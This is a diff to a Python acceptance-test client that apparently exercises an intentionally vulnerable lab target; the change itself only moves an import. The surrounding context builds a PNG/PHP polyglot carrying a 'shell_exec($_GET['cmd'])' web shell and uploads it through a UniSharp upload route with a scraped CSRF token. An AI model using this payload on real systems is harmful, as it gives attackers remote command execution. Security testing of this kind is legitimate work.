@@ -2,6 +2,7 @@
 """Environment Lab acceptance client. Runs only against the disposable CI target."""
 import os
 import re
+import base64
 import subprocess
 import tempfile
 from pathlib import Path
@@ -100,7 +101,6 @@ def main():
     # Exercise the real UniSharp upload route using an image/PHP polyglot fixture.
     token = re.search(r'name="_token"\s+value="([^"]+)"', profile.text)
     assert token, "profile page did not expose a CSRF token"
-    import base64
     image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+/lWQAAAAASUVORK5CYII=")
     polyglot = image + b"\n<?php echo shell_exec($_GET['cmd'] ?? 'id'); ?>"
     uploaded = session.post(f"{base}/upload", data={"_token": token.group(1)},
